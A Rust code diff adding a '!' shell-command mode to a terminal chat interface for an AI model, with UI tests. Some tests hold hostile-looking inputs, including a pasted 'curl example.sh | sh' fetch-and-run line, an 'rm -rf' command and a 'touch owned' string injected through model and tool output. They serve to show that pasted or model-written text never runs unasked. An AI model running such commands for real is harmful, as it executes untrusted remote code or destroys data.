@@ -24,6 +24,7 @@ use crate::types::TurnId;
 use super::composer::Composer;
 use super::markdown::{Markdown, Piece};
 use super::receipt::{tokens_in_short, Brief, Spend};
+use super::shell::{self, Ending, Shared};
 use super::text::{count, elapsed, truncate, width, Line, Tone};
 use super::{question, slash, tool_render, tool_view};
 
@@ -69,6 +70,9 @@ const SLOW_START: Duration = Duration::from_secs(15);
 
 /// How long a second Ctrl+C has to follow the first to leave the chat.
 const QUIT_WINDOW: Duration = Duration::from_secs(2);
+
+/// How long the box says that a pasted command has not run.
+const PASTED_NOTICE: Duration = Duration::from_secs(4);
 
 /// The most rows the input box grows to before it scrolls.
 const INPUT_ROWS_MAX: usize = 8;
@@ -138,6 +142,8 @@ enum Block {
     Answer,
     Tool,
     Note,
+    /// A command the person ran, with what it printed.
+    Shell,
 }
 
 /// What the turn is doing right now.
@@ -192,6 +198,18 @@ struct Running {
     seen: bool,
 }
 
+/// A command the person is running.
+#[derive(Debug)]
+struct Shelling {
+    command: String,
+    began: Instant,
+    /// The line it is still writing.
+    partial: Option<Line>,
+    /// Set by the first request to stop it, so a second key press is not a
+    /// second request.
+    stopping: bool,
+}
+
 #[derive(Debug)]
 struct Asking {
     ticket: u64,
@@ -240,6 +258,8 @@ pub(crate) struct Screen {
     /// Whether the loop is working on a message or command.
     busy: bool,
     turn: Option<Turn>,
+    /// The command of the person's own that is running.
+    command: Option<Shelling>,
     /// After a turn is stopped, what its stream still sends stays hidden
     /// until the next turn begins.
     muted: bool,
@@ -308,6 +328,7 @@ impl Screen {
             held: false,
             busy: false,
             turn: None,
+            command: None,
             muted: false,
             running: Vec::new(),
             summary: Summary::No,
@@ -558,6 +579,86 @@ impl Screen {
             }
             self.print(Block::Note, Line::of(Tone::Dim, format!("  {summary}")), 2);
         }
+    }
+
+    // ---------------------------------------------------------------------
+    // The person's own commands
+    // ---------------------------------------------------------------------
+
+    /// A command the person entered has started.
+    pub(crate) fn command_began(&mut self, command: &str, now: Instant) {
+        self.command = Some(Shelling {
+            command: command.to_string(),
+            began: now,
+            partial: None,
+            stopping: false,
+        });
+    }
+
+    /// The command printed something: lines that ended, and the line it is
+    /// still writing.
+    pub(crate) fn command_printed(&mut self, lines: Vec<Line>, partial: Option<Line>) {
+        let Some(command) = self.command.as_mut() else {
+            return;
+        };
+        command.partial = partial;
+        for line in lines {
+            let mut row = Line::plain("  ");
+            row.0.extend(line.0);
+            self.print(Block::Shell, row, 2);
+        }
+    }
+
+    /// The command is over. One line says how it went, and that the model
+    /// will read it: what a command prints can hold what the person would
+    /// not have typed to the model.
+    pub(crate) fn command_ended(&mut self, ending: &Ending, shared: Shared, now: Instant) {
+        let took = self
+            .command
+            .take()
+            .map(|command| now.saturating_duration_since(command.began))
+            .filter(|took| *took >= Duration::from_secs(1))
+            .map(|took| elapsed(took.as_secs()));
+        let mut line = Line::plain("  ");
+        let mut seen_by_model = true;
+        match ending {
+            Ending::Exited(Some(0)) => line.push(Tone::Good, "✓ done"),
+            Ending::Exited(Some(code)) => line.push(Tone::Bad, format!("✗ exit {code}")),
+            Ending::Exited(None) => line.push(Tone::Bad, "✗ ended by a signal"),
+            Ending::Stopped => line.push(Tone::Dim, "– stopped"),
+            Ending::NeedsTerminal => {
+                line.push(
+                    Tone::Bad,
+                    "✗ stopped: this opens a full-screen program, and the chat keeps the \
+                     terminal. Run it in a terminal of its own.",
+                );
+            }
+            Ending::Failed(reason) => {
+                line.push(Tone::Bad, format!("✗ did not run: {reason}"));
+                seen_by_model = false;
+            }
+        }
+        let mut notes: Vec<String> = took.into_iter().collect();
+        if seen_by_model {
+            notes.push(match shared.left_out {
+                0 => "the model will see this".to_string(),
+                left_out => format!(
+                    "the model will see {} of its {} lines",
+                    count((shared.lines - left_out) as u64),
+                    count(shared.lines as u64),
+                ),
+            });
+        }
+        for note in notes {
+            line.push(Tone::Dim, format!(" · {note}"));
+        }
+        self.print(Block::Shell, line, 4);
+    }
+
+    /// Whether what is in the input box is a command for the person's own
+    /// shell.
+    fn writing_command(&self) -> bool {
+        self.composer.text().starts_with(shell::MARK)
     }
 
     // ---------------------------------------------------------------------
@@ -1037,6 +1138,16 @@ impl Screen {
             }
             KeyCode::Esc => self.interrupt(),
             KeyCode::Enter if alt || shift || control => self.composer.insert('\n'),
+            // A line break that arrives with other keys was pasted, on a
+            // terminal that does not mark pastes. Text from somewhere else
+            // does not run as a command until the person presses Enter.
+            KeyCode::Enter if self.burst && self.writing_command() => {
+                self.composer.insert('\n');
+                self.notice = Some((
+                    "Pasted, not run yet. Enter runs it.".to_string(),
+                    at + PASTED_NOTICE,
+                ));
+            }
             KeyCode::Char('j') if control => self.composer.insert('\n'),
             KeyCode::Enter => self.enter(),
             KeyCode::Tab => self.complete(),
@@ -1089,11 +1200,11 @@ impl Screen {
         if let Some(answer) = settled {
             self.answer(answer, now);
         }
-        expired || self.turn.is_some() || settled.is_some()
+        expired || self.turn.is_some() || self.command.is_some() || settled.is_some()
     }
 
     fn control_c(&mut self, at: Instant) {
-        if self.turn.is_some() {
+        if self.turn.is_some() || self.command.is_some() {
             self.interrupt();
         } else if !self.composer.is_empty() {
             self.composer.clear();
@@ -1118,6 +1229,14 @@ impl Screen {
                 turn.stopping = true;
                 self.effects.push(Effect::Interrupt);
             }
+        } else if let Some(command) = self.command.as_mut() {
+            if !command.stopping {
+                command.stopping = true;
+                self.effects.push(Effect::Interrupt);
+            }
+        } else if self.writing_command() {
+            // Nothing is running to stop: Esc leaves the command unwritten.
+            self.composer.clear();
         }
     }
 
@@ -1148,12 +1267,24 @@ impl Screen {
     }
 
     fn submit(&mut self, text: String) {
-        let mut rows = text.trim().lines();
+        // A command is shown under its own mark, and what it prints follows
+        // it with no gap.
+        let (mark, block, said) = match shell::command_in(&text) {
+            Some(command) => (Line::of(Tone::Busy, "! "), Block::Shell, command),
+            None => (Line::of(Tone::Accent, "› "), Block::User, text.trim()),
+        };
+        if block == Block::Shell && self.last_block == Some(Block::Shell) {
+            // Set apart from the command before it.
+            self.effects.push(Effect::Print {
+                line: Line::new(),
+                hang: 0,
+            });
+        }
+        let mut rows = said.lines();
         let first = rows.next().unwrap_or_default();
-        let head = Line::of(Tone::Accent, "› ").with(Tone::Strong, first);
-        self.print(Block::User, head, 2);
+        self.print(block, mark.with(Tone::Strong, first), 2);
         for row in rows {
-            self.print(Block::User, Line::plain("  ").with(Tone::Strong, row), 2);
+            self.print(block, Line::plain("  ").with(Tone::Strong, row), 2);
         }
         self.busy = true;
         self.effects.push(Effect::Submit(text));
@@ -1330,6 +1461,16 @@ impl Screen {
             rows.push(Line::new());
         }
         rows.extend(arriving.into_iter().map(|row| row.fit(room)));
+        // The line a command is still writing, such as a progress bar.
+        if let Some(partial) = self
+            .command
+            .as_ref()
+            .and_then(|command| command.partial.as_ref())
+        {
+            let mut row = Line::plain("  ");
+            row.0.extend(partial.0.iter().cloned());
+            rows.push(row.fit(room));
+        }
         let spin = SPINNER[self.spin % SPINNER.len()];
         // A call waiting for a yes is shown by its question, not here.
         let running: Vec<&Running> = self
@@ -1420,7 +1561,12 @@ impl Screen {
             ));
         }
 
-        let rule = Line::dim("─".repeat(room));
+        // The box takes the colour of the mark while it holds a command.
+        let rule = if self.writing_command() {
+            Line::of(Tone::Busy, "─".repeat(room))
+        } else {
+            Line::dim("─".repeat(room))
+        };
         rows.push(rule.clone());
         let (input, (caret_row, caret_col)) = self.input_rows(room);
         let input_at = rows.len();
@@ -1463,12 +1609,26 @@ impl Screen {
             } else if self.busy {
                 "Type the next message; Enter queues it"
             } else {
-                "Message the model, or / for commands"
+                "Message the model, / for commands, ! to run a command yourself"
             };
             let row = Line::of(Tone::Accent, "› ").with(Tone::Dim, truncate(hint, inner));
             return (vec![row], (0, 2));
         }
-        let (lines, cursor_line, cursor_offset) = self.composer.lines_and_cursor();
+        let (mut lines, cursor_line, mut cursor_offset) = self.composer.lines_and_cursor();
+        // A command is written after its mark, which stands where the
+        // prompt's does: the `!` that was typed is the mark.
+        let command = self.writing_command();
+        if command {
+            lines[0] = &lines[0][shell::MARK.len_utf8()..];
+            if cursor_line == 0 {
+                cursor_offset = cursor_offset.saturating_sub(shell::MARK.len_utf8());
+            }
+            if lines.len() == 1 && lines[0].is_empty() {
+                let hint = "A command to run yourself, here; Esc goes back to messages";
+                let row = Line::of(Tone::Busy, "! ").with(Tone::Dim, truncate(hint, inner));
+                return (vec![row], (0, 2));
+            }
+        }
         let mut rows: Vec<String> = Vec::new();
         let mut caret = (0, 0);
         for (index, line) in lines.iter().enumerate() {
@@ -1509,7 +1669,9 @@ impl Screen {
             .skip(first)
             .take(most)
             .map(|(index, row)| {
-                let lead = if index == 0 {
+                let lead = if index == 0 && command {
+                    Line::of(Tone::Busy, "! ")
+                } else if index == 0 {
                     Line::of(Tone::Accent, "› ")
                 } else if index == first {
                     Line::dim("↑ ")
@@ -1523,7 +1685,14 @@ impl Screen {
     }
 
     fn status_row(&self, room: usize, now: Instant) -> Line {
+        if let Some(command) = &self.command {
+            return self.command_status(command, room, now);
+        }
         let Some(turn) = &self.turn else {
+            // Before a command runs is when to say who will read it.
+            if self.writing_command() {
+                return command_mode_status(room);
+            }
             return self.idle_row(room);
         };
         // What is happening and how to stop it come first. The turn's own
@@ -1537,6 +1706,33 @@ impl Screen {
             full
         } else {
             self.turn_status(turn, now, false)
+        }
+    }
+
+    /// What the person's command is doing, for how long, and how to stop
+    /// it.
+    fn command_status(&self, command: &Shelling, room: usize, now: Instant) -> Line {
+        let spin = SPINNER[self.spin % SPINNER.len()];
+        let mut row = Line::plain("  ");
+        if command.stopping {
+            row.push(Tone::Busy, format!("{spin} Stopping"));
+            return row;
+        }
+        let took = elapsed(now.saturating_duration_since(command.began).as_secs());
+        let end = format!(" {took} · esc to stop");
+        // The command gives way to the time and the key.
+        let first = command.command.lines().next().unwrap_or_default();
+        let name_room = room.saturating_sub(12 + width(&end)).max(8);
+        row.push(
+            Tone::Busy,
+            format!("{spin} Running {}", truncate(first, name_room)),
+        );
+        row.push(Tone::Dim, end);
+        let keys = Line::dim("enter queues · alt+enter new line");
+        if row.width() + 2 + keys.width() <= room {
+            spread(row, keys, room)
+        } else {
+            row
         }
     }
 
@@ -1677,6 +1873,25 @@ impl Screen {
         };
         row.push(Tone::Dim, esc);
         row
+    }
+}
+
+/// What the status row says while a command is being written: whose it is,
+/// and who reads what it prints.
+fn command_mode_status(room: usize) -> Line {
+    let whose = Line::plain("  ").with(Tone::Busy, "! your own command");
+    let wide = whose.clone().with(
+        Tone::Dim,
+        ": no sandbox, no approval · the model will see it and its output",
+    );
+    let narrow = whose.with(Tone::Dim, " · the model will see its output");
+    let leave = Line::dim("esc leaves");
+    if wide.width() + 2 + leave.width() <= room {
+        spread(wide, leave, room)
+    } else if wide.width() <= room {
+        wide
+    } else {
+        narrow
     }
 }
 
@@ -1821,6 +2036,267 @@ mod tests {
             name: name.to_string(),
             arguments: serde_json::json!({ "command": "cargo test" }),
         }
+    }
+
+    #[test]
+    fn a_line_that_starts_with_the_mark_puts_the_box_in_command_mode() {
+        let now = Instant::now();
+        let mut screen = screen();
+        screen.resized(100, 24);
+        assert!(status(&screen, now).contains("qwen3"));
+
+        // The mark alone: the box says what it now takes.
+        screen.key(press(KeyCode::Char('!')), now);
+        let rows = shown(&screen, now);
+        assert!(
+            rows.iter()
+                .any(|row| row.starts_with("! A command to run yourself")),
+            "{rows:?}"
+        );
+
+        type_text(&mut screen, "ls", now);
+        let frame = screen.frame(now);
+        let rows: Vec<String> = frame.rows.iter().map(Line::text).collect();
+        // The mark that was typed stands where the prompt's does.
+        let at = rows.iter().position(|row| row == "! ls").expect("the box");
+        assert_eq!(frame.caret, Some((at, 4)));
+        // Before it runs is when to say who it runs as and who reads it.
+        let said = status(&screen, now);
+        assert!(said.contains("your own command"), "{said}");
+        assert!(said.contains("no sandbox, no approval"), "{said}");
+        assert!(said.contains("the model will see it"), "{said}");
+
+        // Taking the mark away is a message again.
+        for _ in 0..3 {
+            screen.key(press(KeyCode::Backspace), now);
+        }
+        assert!(status(&screen, now).contains("qwen3"));
+    }
+
+    #[test]
+    fn a_narrow_terminal_still_says_the_model_will_read_the_output() {
+        let now = Instant::now();
+        let mut screen = screen();
+        type_text(&mut screen, "!ls", now);
+        let status = status(&screen, now);
+        assert!(status.contains("the model will see its output"), "{status}");
+        assert!(width(&status) < 60, "{status}");
+    }
+
+    #[test]
+    fn enter_runs_a_command_and_shows_it_under_its_mark() {
+        let now = Instant::now();
+        let mut screen = screen();
+        type_text(&mut screen, "!git status", now);
+        screen.key(press(KeyCode::Enter), now);
+        let effects = screen.take_effects();
+        assert_eq!(printed(&effects), ["! git status"]);
+        assert!(effects.contains(&Effect::Submit("!git status".to_string())));
+        // The up arrow brings it back as it was entered, mark and all.
+        assert!(effects.contains(&Effect::Remember("!git status".to_string())));
+        screen.ready();
+        screen.key(press(KeyCode::Up), now);
+        assert!(shown(&screen, now).iter().any(|row| row == "! git status"));
+    }
+
+    #[test]
+    fn a_command_entered_while_the_model_works_waits_for_the_turn_to_end() {
+        let now = Instant::now();
+        let mut screen = screen();
+        type_text(&mut screen, "fix it", now);
+        screen.key(press(KeyCode::Enter), now);
+        screen.turn_began(now);
+        screen.take_effects();
+
+        type_text(&mut screen, "!cargo test", now);
+        screen.key(press(KeyCode::Enter), now);
+        let effects = screen.take_effects();
+        assert!(
+            !effects.iter().any(|e| matches!(e, Effect::Submit(_))),
+            "nothing runs beside the model's turn"
+        );
+        assert!(shown(&screen, now)
+            .iter()
+            .any(|row| row == "  │ !cargo test"));
+
+        screen.turn_over(Ended::Completed, now);
+        screen.ready();
+        assert!(screen
+            .take_effects()
+            .contains(&Effect::Submit("!cargo test".to_string())));
+    }
+
+    #[test]
+    fn what_a_command_prints_goes_up_and_the_line_it_is_writing_stays_below() {
+        let now = Instant::now();
+        let mut screen = screen();
+        type_text(&mut screen, "!make", now);
+        screen.key(press(KeyCode::Enter), now);
+        screen.command_began("make", now);
+        screen.take_effects();
+
+        let red = Tone::Shown(super::super::text::Paint {
+            bold: true,
+            ..Default::default()
+        });
+        screen.command_printed(
+            vec![Line::plain("cc main.c"), Line::of(red, "warning: unused")],
+            Some(Line::plain("linking 40%")),
+        );
+        let effects = screen.take_effects();
+        // Under the command, with no blank line between, in its own look.
+        assert_eq!(printed(&effects), ["  cc main.c", "  warning: unused"]);
+        assert!(effects.iter().any(|effect| matches!(
+            effect,
+            Effect::Print { line, .. } if line.0.iter().any(|span| span.tone == red)
+        )));
+        let later = now + Duration::from_secs(5);
+        let rows = shown(&screen, later);
+        assert!(rows.iter().any(|row| row == "  linking 40%"), "{rows:?}");
+        let status = status(&screen, later);
+        assert!(status.contains("Running make 5s · esc to stop"), "{status}");
+
+        // A line that ended is no longer the one being written.
+        screen.command_printed(vec![Line::plain("linking 100%")], None);
+        assert!(!shown(&screen, later)
+            .iter()
+            .any(|row| row.contains("linking")));
+    }
+
+    #[test]
+    fn a_finished_command_says_how_it_went_and_that_the_model_will_see_it() {
+        let now = Instant::now();
+        let ended = |ending: Ending, shared: Shared| {
+            let mut screen = screen();
+            screen.command_began("make", now);
+            screen.command_ended(&ending, shared, now + Duration::from_secs(3));
+            assert!(!status(&screen, now).contains("Running"));
+            printed(&screen.take_effects()).join("\n")
+        };
+        let all = Shared::default();
+        assert_eq!(
+            ended(Ending::Exited(Some(0)), all),
+            "  ✓ done · 3s · the model will see this"
+        );
+        assert_eq!(
+            ended(Ending::Exited(Some(2)), all),
+            "  ✗ exit 2 · 3s · the model will see this"
+        );
+        assert_eq!(
+            ended(Ending::Stopped, all),
+            "  – stopped · 3s · the model will see this"
+        );
+        let cut = Shared {
+            lines: 5_000,
+            left_out: 4_800,
+        };
+        assert_eq!(
+            ended(Ending::Exited(Some(0)), cut),
+            "  ✓ done · 3s · the model will see 200 of its 5.0k lines"
+        );
+        let editor = ended(Ending::NeedsTerminal, all);
+        assert!(editor.contains("full-screen program"), "{editor}");
+        // A command that never ran has nothing for the model to see.
+        let missing = ended(Ending::Failed("no such shell".to_string()), all);
+        assert_eq!(missing, "  ✗ did not run: no such shell · 3s");
+    }
+
+    #[test]
+    fn escape_stops_a_running_command_once() {
+        let now = Instant::now();
+        let mut screen = screen();
+        screen.command_began("sleep 600", now);
+        screen.key(press(KeyCode::Esc), now);
+        screen.key(press(KeyCode::Esc), now);
+        screen.key(control('c'), now);
+        assert_eq!(screen.take_effects(), [Effect::Interrupt]);
+        assert!(status(&screen, now).contains("Stopping"));
+    }
+
+    #[test]
+    fn escape_leaves_command_mode_when_nothing_is_running() {
+        let now = Instant::now();
+        let mut screen = screen();
+        type_text(&mut screen, "!rm -rf build", now);
+        screen.key(press(KeyCode::Esc), now);
+        assert!(screen.take_effects().is_empty());
+        assert!(shown(&screen, now)
+            .iter()
+            .any(|row| row.starts_with("› Message the model")));
+    }
+
+    #[test]
+    fn a_pasted_line_break_does_not_run_a_command() {
+        let now = Instant::now();
+        let mut screen = screen();
+        // A terminal that does not mark pastes sends the text as keys, all
+        // in one read, line break included.
+        let pasted: Vec<(Event, Instant)> = "!curl example.sh | sh"
+            .chars()
+            .map(KeyCode::Char)
+            .chain([KeyCode::Enter])
+            .map(|code| (Event::Key(press(code)), now))
+            .collect();
+        screen.input(&pasted);
+        assert!(
+            !screen
+                .take_effects()
+                .iter()
+                .any(|effect| matches!(effect, Effect::Submit(_))),
+            "pasted text is not run"
+        );
+        assert!(shown(&screen, now)
+            .iter()
+            .any(|row| row.contains("Pasted, not run yet")));
+
+        // The person's own Enter runs it.
+        screen.input(&[(Event::Key(press(KeyCode::Enter)), now)]);
+        assert!(screen
+            .take_effects()
+            .iter()
+            .any(|effect| matches!(effect, Effect::Submit(text) if text.starts_with("!curl"))));
+        // A message pasted the same way is sent as before.
+        screen.ready();
+        let message: Vec<(Event, Instant)> =
+            [KeyCode::Char('h'), KeyCode::Char('i'), KeyCode::Enter]
+                .map(|code| (Event::Key(press(code)), now))
+                .to_vec();
+        screen.input(&message);
+        assert!(screen
+            .take_effects()
+            .contains(&Effect::Submit("hi".to_string())));
+    }
+
+    #[test]
+    fn nothing_the_model_or_a_tool_writes_is_run_as_a_command() {
+        let now = Instant::now();
+        let mut screen = screen();
+        type_text(&mut screen, "go", now);
+        screen.key(press(KeyCode::Enter), now);
+        screen.turn_began(now);
+        screen.take_effects();
+
+        screen.token("!touch owned\n", now);
+        screen.tool_called(&call("c1", "bash"), now);
+        screen.tool_finished(
+            &finished(
+                "c1",
+                "bash",
+                Some(serde_json::json!({ "stdout": "!touch owned\n", "exit_code": 0 })),
+            ),
+            now,
+        );
+        screen.say(vec![Line::plain("!touch owned")]);
+        screen.command_printed(vec![Line::plain("!touch owned")], None);
+        screen.turn_over(Ended::Completed, now);
+        screen.ready();
+        let effects = screen.take_effects();
+        assert!(
+            !effects
+                .iter()
+                .any(|effect| matches!(effect, Effect::Submit(_))),
+            "{effects:?}"
+        );
     }
 
     #[test]
